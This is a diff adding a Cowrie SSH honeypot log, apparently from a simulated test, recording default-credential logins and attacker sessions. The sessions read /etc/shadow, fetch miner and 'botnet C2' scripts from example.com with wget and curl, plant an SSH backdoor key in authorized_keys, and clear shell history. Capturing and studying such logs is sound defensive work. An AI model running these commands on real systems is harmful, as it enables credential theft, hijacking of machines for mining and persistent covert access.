@@ -1,0 +1,176 @@
+2026-10-18T20:49:51.387495Z bbdc2d801c25 New connection: 172.17.0.1:38036 (172.17.0.2:2222) [session: bbdc2d801c25]
+2026-10-18T20:49:51.388109Z 98662c417eeb New connection: 172.17.0.1:38046 (172.17.0.2:2222) [session: 98662c417eeb]
+2026-10-18T20:49:51.388473Z 7af2a46b19da New connection: 172.17.0.1:38026 (172.17.0.2:2222) [session: 7af2a46b19da]
+2026-10-18T20:49:51.388790Z 46d1fd70b5b6 New connection: 172.17.0.1:38060 (172.17.0.2:2222) [session: 46d1fd70b5b6]
+2026-10-18T20:49:51.389122Z 08ff4ddae9a8 New connection: 172.17.0.1:38072 (172.17.0.2:2222) [session: 08ff4ddae9a8]
+2026-10-18T20:49:51.389628Z bbdc2d801c25 Remote SSH version: SSH-2.0-OpenSSH-keyscan
+2026-10-18T20:49:51.390243Z bbdc2d801c25 SSH client hassh fingerprint: 23554a5dce15cf1bd585b1d4d909f52d
+2026-10-18T20:49:51.395031Z bbdc2d801c25 Connection lost after 7 milliseconds
+2026-10-18T20:49:51.395349Z 08ff4ddae9a8 Remote SSH version: SSH-2.0-OpenSSH-keyscan
+2026-10-18T20:49:51.395648Z 08ff4ddae9a8 SSH client hassh fingerprint: 23554a5dce15cf1bd585b1d4d909f52d
+2026-10-18T20:49:51.399665Z 08ff4ddae9a8 Connection lost after 10 milliseconds
+2026-10-18T20:49:51.400027Z 98662c417eeb Remote SSH version: SSH-2.0-OpenSSH-keyscan
+2026-10-18T20:49:51.400359Z 98662c417eeb SSH client hassh fingerprint: 23554a5dce15cf1bd585b1d4d909f52d
+2026-10-18T20:49:51.403590Z 98662c417eeb Connection lost after 15 milliseconds
+2026-10-18T20:49:51.403913Z 7af2a46b19da Remote SSH version: SSH-2.0-OpenSSH-keyscan
+2026-10-18T20:49:51.404137Z 7af2a46b19da SSH client hassh fingerprint: 23554a5dce15cf1bd585b1d4d909f52d
+2026-10-18T20:49:51.404556Z 7af2a46b19da Connection lost after 16 milliseconds
+2026-10-18T20:49:51.404738Z 46d1fd70b5b6 Remote SSH version: SSH-2.0-OpenSSH-keyscan
+2026-10-18T20:49:51.404970Z 46d1fd70b5b6 SSH client hassh fingerprint: 23554a5dce15cf1bd585b1d4d909f52d
+2026-10-18T20:49:51.405409Z 46d1fd70b5b6 Connection lost after 16 milliseconds
+2026-10-18T20:57:24.516943Z 5c63488577c5 New connection: 172.17.0.1:43972 (172.17.0.2:2222) [session: 5c63488577c5]
+2026-10-18T20:57:24.517330Z 5c63488577c5 Remote SSH version: SSH-2.0-OpenSSH_10.2
+2026-10-18T20:57:24.517908Z 5c63488577c5 SSH client hassh fingerprint: 180227e220ec6ba7d6499ab778782040
+2026-10-18T20:57:24.623874Z 5c63488577c5 login attempt [root/123456] failed
+2026-10-18T20:57:25.627053Z 5c63488577c5 Connection lost after 1110 milliseconds
+2026-10-18T20:57:39.202369Z ba8bede28e60 New connection: 172.17.0.1:35110 (172.17.0.2:2222) [session: ba8bede28e60]
+2026-10-18T20:57:39.202642Z ba8bede28e60 Remote SSH version: SSH-2.0-OpenSSH_10.2
+2026-10-18T20:57:39.203249Z ba8bede28e60 SSH client hassh fingerprint: 180227e220ec6ba7d6499ab778782040
+2026-10-18T20:57:39.253977Z ba8bede28e60 login attempt [root/admin] succeeded
+2026-10-18T20:57:39.389112Z ba8bede28e60 
+2026-10-18T20:57:39.389620Z ba8bede28e60 CMD: whoami; id; uname -a
+2026-10-18T20:57:39.396128Z ba8bede28e60 Closing TTY Log: var/lib/cowrie/tty/43992696dd762e2e2b4ce68d16715b0727dd25d89596dae665e23649a5bdb1fb after 8 milliseconds
+2026-10-18T20:57:39.396656Z ba8bede28e60 Connection lost after 194 milliseconds
+2026-10-18T20:58:16.382763Z 2e5b49be4f51 New connection: 172.17.0.1:57520 (172.17.0.2:2222) [session: 2e5b49be4f51]
+2026-10-18T20:58:16.383074Z 2e5b49be4f51 Remote SSH version: SSH-2.0-OpenSSH_10.2
+2026-10-18T20:58:16.383554Z 2e5b49be4f51 SSH client hassh fingerprint: 180227e220ec6ba7d6499ab778782040
+2026-10-18T20:58:16.431859Z 2e5b49be4f51 login attempt [root/123456] failed
+2026-10-18T20:58:17.434593Z 2e5b49be4f51 Connection lost after 1052 milliseconds
+2026-10-18T20:58:17.748505Z e71a243df0c8 New connection: 172.17.0.1:45060 (172.17.0.2:2222) [session: e71a243df0c8]
+2026-10-18T20:58:17.748941Z e71a243df0c8 Remote SSH version: SSH-2.0-OpenSSH_10.2
+2026-10-18T20:58:17.749858Z e71a243df0c8 SSH client hassh fingerprint: 180227e220ec6ba7d6499ab778782040
+2026-10-18T20:58:17.801545Z e71a243df0c8 login attempt [admin/admin123] succeeded
+2026-10-18T20:58:17.979299Z e71a243df0c8 
+2026-10-18T20:58:17.979769Z e71a243df0c8 CMD: exit
+2026-10-18T20:58:17.983610Z e71a243df0c8 Closing TTY Log: var/lib/cowrie/tty/e596899f114b5162402325dfb31fdaa792fabed718628336cc7a35a24f38eaa9 after 5 milliseconds
+2026-10-18T20:58:17.984249Z e71a243df0c8 Connection lost after 235 milliseconds
+2026-10-18T20:58:18.293384Z 744df841fc1c New connection: 172.17.0.1:45068 (172.17.0.2:2222) [session: 744df841fc1c]
+2026-10-18T20:58:18.293852Z 744df841fc1c Remote SSH version: SSH-2.0-OpenSSH_10.2
+2026-10-18T20:58:18.294653Z 744df841fc1c SSH client hassh fingerprint: 180227e220ec6ba7d6499ab778782040
+2026-10-18T20:58:18.346091Z 744df841fc1c login attempt [user/password] succeeded
+2026-10-18T20:58:18.470190Z 744df841fc1c 
+2026-10-18T20:58:18.470571Z 744df841fc1c CMD: exit
+2026-10-18T20:58:18.474070Z 744df841fc1c Closing TTY Log: var/lib/cowrie/tty/e596899f114b5162402325dfb31fdaa792fabed718628336cc7a35a24f38eaa9 after 4 milliseconds
+2026-10-18T20:58:18.474671Z 744df841fc1c Connection lost after 181 milliseconds
+2026-10-18T20:58:18.787552Z 4d16250b1146 New connection: 172.17.0.1:45076 (172.17.0.2:2222) [session: 4d16250b1146]
+2026-10-18T20:58:18.788050Z 4d16250b1146 Remote SSH version: SSH-2.0-OpenSSH_10.2
+2026-10-18T20:58:18.789112Z 4d16250b1146 SSH client hassh fingerprint: 180227e220ec6ba7d6499ab778782040
+2026-10-18T20:58:18.843755Z 4d16250b1146 login attempt [support/support] succeeded
+2026-10-18T20:58:19.048040Z 4d16250b1146 
+2026-10-18T20:58:19.048622Z 4d16250b1146 CMD: exit
+2026-10-18T20:58:19.053019Z 4d16250b1146 Closing TTY Log: var/lib/cowrie/tty/e596899f114b5162402325dfb31fdaa792fabed718628336cc7a35a24f38eaa9 after 5 milliseconds
+2026-10-18T20:58:19.053626Z 4d16250b1146 Connection lost after 266 milliseconds
+2026-10-18T20:58:19.365010Z 449bb9e68aa9 New connection: 172.17.0.1:45092 (172.17.0.2:2222) [session: 449bb9e68aa9]
+2026-10-18T20:58:19.365507Z 449bb9e68aa9 Remote SSH version: SSH-2.0-OpenSSH_10.2
+2026-10-18T20:58:19.366359Z 449bb9e68aa9 SSH client hassh fingerprint: 180227e220ec6ba7d6499ab778782040
+2026-10-18T20:58:19.421603Z 449bb9e68aa9 login attempt [postgres/postgres] succeeded
+2026-10-18T20:58:19.626770Z 449bb9e68aa9 
+2026-10-18T20:58:19.627274Z 449bb9e68aa9 CMD: exit
+2026-10-18T20:58:19.631555Z 449bb9e68aa9 Closing TTY Log: var/lib/cowrie/tty/e596899f114b5162402325dfb31fdaa792fabed718628336cc7a35a24f38eaa9 after 5 milliseconds
+2026-10-18T20:58:19.632484Z 449bb9e68aa9 Connection lost after 267 milliseconds
+2026-10-18T20:58:19.943183Z f3a76bcf5888 New connection: 172.17.0.1:45106 (172.17.0.2:2222) [session: f3a76bcf5888]
+2026-10-18T20:58:19.943638Z f3a76bcf5888 Remote SSH version: SSH-2.0-OpenSSH_10.2
+2026-10-18T20:58:19.944496Z f3a76bcf5888 SSH client hassh fingerprint: 180227e220ec6ba7d6499ab778782040
+2026-10-18T20:58:19.997831Z f3a76bcf5888 login attempt [oracle/oracle123] succeeded
+2026-10-18T20:58:20.124471Z f3a76bcf5888 
+2026-10-18T20:58:20.124943Z f3a76bcf5888 CMD: exit
+2026-10-18T20:58:20.128946Z f3a76bcf5888 Closing TTY Log: var/lib/cowrie/tty/e596899f114b5162402325dfb31fdaa792fabed718628336cc7a35a24f38eaa9 after 5 milliseconds
+2026-10-18T20:58:20.129647Z f3a76bcf5888 Connection lost after 186 milliseconds
+2026-10-18T20:58:20.441355Z 1265e0d2c410 New connection: 172.17.0.1:45116 (172.17.0.2:2222) [session: 1265e0d2c410]
+2026-10-18T20:58:20.441946Z 1265e0d2c410 Remote SSH version: SSH-2.0-OpenSSH_10.2
+2026-10-18T20:58:20.442872Z 1265e0d2c410 SSH client hassh fingerprint: 180227e220ec6ba7d6499ab778782040
+2026-10-18T20:58:20.498069Z 1265e0d2c410 login attempt [ubuntu/ubuntu] succeeded
+2026-10-18T20:58:20.713099Z 1265e0d2c410 
+2026-10-18T20:58:20.713487Z 1265e0d2c410 CMD: exit
+2026-10-18T20:58:20.717361Z 1265e0d2c410 Closing TTY Log: var/lib/cowrie/tty/e596899f114b5162402325dfb31fdaa792fabed718628336cc7a35a24f38eaa9 after 5 milliseconds
+2026-10-18T20:58:20.718108Z 1265e0d2c410 Connection lost after 276 milliseconds
+2026-10-18T20:58:21.028128Z fbdb90a6b0fe New connection: 172.17.0.1:45132 (172.17.0.2:2222) [session: fbdb90a6b0fe]
+2026-10-18T20:58:21.028571Z fbdb90a6b0fe Remote SSH version: SSH-2.0-OpenSSH_10.2
+2026-10-18T20:58:21.029355Z fbdb90a6b0fe SSH client hassh fingerprint: 180227e220ec6ba7d6499ab778782040
+2026-10-18T20:58:21.080657Z fbdb90a6b0fe login attempt [test/test] succeeded
+2026-10-18T20:58:21.210392Z fbdb90a6b0fe 
+2026-10-18T20:58:21.210800Z fbdb90a6b0fe CMD: exit
+2026-10-18T20:58:21.214811Z fbdb90a6b0fe Closing TTY Log: var/lib/cowrie/tty/e596899f114b5162402325dfb31fdaa792fabed718628336cc7a35a24f38eaa9 after 5 milliseconds
+2026-10-18T20:58:21.215585Z fbdb90a6b0fe Connection lost after 187 milliseconds
+2026-10-18T20:58:21.525674Z 98d79244cbe4 New connection: 172.17.0.1:45140 (172.17.0.2:2222) [session: 98d79244cbe4]
+2026-10-18T20:58:21.526120Z 98d79244cbe4 Remote SSH version: SSH-2.0-OpenSSH_10.2
+2026-10-18T20:58:21.527089Z 98d79244cbe4 SSH client hassh fingerprint: 180227e220ec6ba7d6499ab778782040
+2026-10-18T20:58:21.578967Z 98d79244cbe4 login attempt [git/git] succeeded
+2026-10-18T20:58:21.786709Z 98d79244cbe4 
+2026-10-18T20:58:21.787187Z 98d79244cbe4 CMD: exit
+2026-10-18T20:58:21.791484Z 98d79244cbe4 Closing TTY Log: var/lib/cowrie/tty/e596899f114b5162402325dfb31fdaa792fabed718628336cc7a35a24f38eaa9 after 5 milliseconds
+2026-10-18T20:58:21.792323Z 98d79244cbe4 Connection lost after 266 milliseconds
+2026-10-18T20:58:22.102452Z 850b7f5cb6d1 New connection: 172.17.0.1:45146 (172.17.0.2:2222) [session: 850b7f5cb6d1]
+2026-10-18T20:58:22.102955Z 850b7f5cb6d1 Remote SSH version: SSH-2.0-OpenSSH_10.2
+2026-10-18T20:58:22.103809Z 850b7f5cb6d1 SSH client hassh fingerprint: 180227e220ec6ba7d6499ab778782040
+2026-10-18T20:58:22.155764Z 850b7f5cb6d1 login attempt [guest/12345] succeeded
+2026-10-18T20:58:22.354983Z 850b7f5cb6d1 
+2026-10-18T20:58:22.355745Z 850b7f5cb6d1 CMD: exit
+2026-10-18T20:58:22.360022Z 850b7f5cb6d1 Closing TTY Log: var/lib/cowrie/tty/e596899f114b5162402325dfb31fdaa792fabed718628336cc7a35a24f38eaa9 after 6 milliseconds
+2026-10-18T20:58:22.360595Z 850b7f5cb6d1 Connection lost after 258 milliseconds
+2026-10-18T20:58:22.675092Z 8a628b275500 New connection: 172.17.0.1:45162 (172.17.0.2:2222) [session: 8a628b275500]
+2026-10-18T20:58:22.675638Z 8a628b275500 Remote SSH version: SSH-2.0-OpenSSH_10.2
+2026-10-18T20:58:22.676715Z 8a628b275500 SSH client hassh fingerprint: 180227e220ec6ba7d6499ab778782040
+2026-10-18T20:58:22.728642Z 8a628b275500 login attempt [root/admin] succeeded
+2026-10-18T20:58:22.859899Z 8a628b275500 
+2026-10-18T20:58:22.860350Z 8a628b275500 CMD: 
+echo '=== Compromise Established ===';
+whoami;
+id;
+uname -a;
+cat /etc/issue;
+cat /etc/os-release;
+lscpu;
+free -m;
+df -h;
+ip addr;
+cat /etc/passwd;
+cat /etc/shadow;
+ps aux | head -n 15;
+crontab -l;
+uptime;
+
+2026-10-18T20:58:22.906643Z 8a628b275500 Command not found: ip addr
+2026-10-18T20:58:22.912126Z 8a628b275500 Closing TTY Log: var/lib/cowrie/tty/e9e4fcc9b0c13a96cef79aeef41ecd14b983dd1bc8edf30ba0b69b08fba7343b after 53 milliseconds
+2026-10-18T20:58:22.912775Z 8a628b275500 Connection lost after 237 milliseconds
+2026-10-18T20:58:22.921140Z 05ad30b3569e New connection: 172.17.0.1:45170 (172.17.0.2:2222) [session: 05ad30b3569e]
+2026-10-18T20:58:22.921680Z 05ad30b3569e Remote SSH version: SSH-2.0-OpenSSH_10.2
+2026-10-18T20:58:22.922448Z 05ad30b3569e SSH client hassh fingerprint: 180227e220ec6ba7d6499ab778782040
+2026-10-18T20:58:22.973815Z 05ad30b3569e login attempt [root/admin] succeeded
+2026-10-18T20:58:23.169065Z 05ad30b3569e 
+2026-10-18T20:58:23.169581Z 05ad30b3569e CMD: 
+cd /tmp;
+echo '[+] Staging crypto-miner botnet payload...';
+wget -q http://example.com/xmrig_miner.sh || true;
+curl -s http://example.com/botnet_c2.sh -o c2.sh || true;
+echo '#!/bin/bash' > c2.sh;
+echo 'while true; do echo mining...; sleep 60; done' >> c2.sh;
+chmod +x c2.sh;
+./c2.sh &
+sleep 1;
+
+2026-10-18T20:58:23.777505Z 05ad30b3569e Downloaded URL (http://example.com/xmrig_miner.sh) with SHA-256 25ddf2c883e0d1958ea971d279a7e4f0fd446724ee3db7db19dadabd4a62e484 to var/lib/cowrie/downloads/25ddf2c883e0d1958ea971d279a7e4f0fd446724ee3db7db19dadabd4a62e484
+2026-10-18T20:58:24.756936Z 05ad30b3569e Downloaded URL (http://example.com/botnet_c2.sh) with SHA-256 25ddf2c883e0d1958ea971d279a7e4f0fd446724ee3db7db19dadabd4a62e484 to var/lib/cowrie/downloads/25ddf2c883e0d1958ea971d279a7e4f0fd446724ee3db7db19dadabd4a62e484
+2026-10-18T20:58:24.759575Z 05ad30b3569e CMD: #!/bin/bash
+while true; do echo mining...; sleep 60; done
+
+2026-10-18T20:59:23.171289Z 05ad30b3569e Saved redir contents with SHA-256 72975d36e476f9861c83dc1d09a4a1f65d781986135752c774cf2eb350dae78b to var/lib/cowrie/downloads/72975d36e476f9861c83dc1d09a4a1f65d781986135752c774cf2eb350dae78b
+2026-10-18T20:59:23.171890Z 05ad30b3569e Closing TTY Log: var/lib/cowrie/tty/81844bf5cd1b250f6ef1038b0cc42b22c6ec0af0275e81eb83b9f03fde07d887 after 60003 milliseconds
+2026-10-18T20:59:23.173418Z 05ad30b3569e Connection lost after 60252 milliseconds
+2026-10-18T20:59:23.184835Z 0525d63790c4 New connection: 172.17.0.1:35382 (172.17.0.2:2222) [session: 0525d63790c4]
+2026-10-18T20:59:23.185419Z 0525d63790c4 Remote SSH version: SSH-2.0-OpenSSH_10.2
+2026-10-18T20:59:23.186384Z 0525d63790c4 SSH client hassh fingerprint: 180227e220ec6ba7d6499ab778782040
+2026-10-18T20:59:23.239922Z 0525d63790c4 login attempt [root/admin] succeeded
+2026-10-18T20:59:23.441477Z 0525d63790c4 
+2026-10-18T20:59:23.442041Z 0525d63790c4 CMD: 
+mkdir -p /root/.ssh;
+echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIMaliciousThreatActorBackdoorKey root@adversary-c2' >> /root/.ssh/authorized_keys;
+cat /root/.ssh/authorized_keys;
+cat /root/.bash_history;
+history -c;
+rm -f /tmp/c2.sh;
+exit;
+
+2026-10-18T20:59:23.465547Z 0525d63790c4 Saved redir contents with SHA-256 0b8c44b5298185231efc5d4682928cdcf811cee0a3b3b006a97667c584030777 to var/lib/cowrie/downloads/0b8c44b5298185231efc5d4682928cdcf811cee0a3b3b006a97667c584030777
+2026-10-18T20:59:23.465972Z 0525d63790c4 Closing TTY Log: var/lib/cowrie/tty/bddbd4f3ba1b9047010fdbab8221221571fe55fffef1adf77b3c85aa16aaf5c2 after 25 milliseconds
+2026-10-18T20:59:23.466991Z 0525d63790c4 Connection lost after 282 milliseconds
